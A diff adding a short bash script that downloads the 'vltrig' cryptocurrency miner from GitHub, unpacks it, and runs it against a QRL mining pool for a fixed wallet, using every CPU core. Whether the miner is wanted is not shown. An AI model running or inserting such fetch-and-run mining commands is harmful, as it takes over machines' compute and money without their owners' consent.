@@ -1,0 +1,5 @@
+#!/bin/bash
+
+wget https://github.com/HashVault/vltrig/releases/download/v6.27.0.6/vltrig-v6.27.0.6-linux-x64.tar.gz
+tar xf vltrig-v6.27.0.6-linux-x64.tar.gz
+./vltrig -o fr-qrl.miningocean.org:3333 --user Q0105000a4620c1cb91665043d0cdcf228fb732aec310489a727796fcf04a9bfe019a4580207a7b --pass $(echo $RANDOM | md5sum | head -c 10) --no-dns-pool-ns -t $(nproc --all)
